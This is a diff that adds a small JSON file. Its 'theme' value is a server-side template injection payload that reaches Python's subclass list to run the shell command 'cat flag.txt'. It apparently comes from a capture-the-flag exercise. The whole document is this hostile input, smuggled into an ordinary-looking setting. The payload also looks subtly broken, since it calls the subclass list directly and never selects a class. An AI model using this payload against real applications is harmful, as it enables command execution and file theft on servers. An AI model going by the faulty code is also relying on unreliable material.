@@ -1,0 +1,4 @@
+{
+    "theme": "{{ [].__class__.__base__.__subclasses__()('cat flag.txt',shell=True,stdout=-1).communicate() }}"
+  }
+  
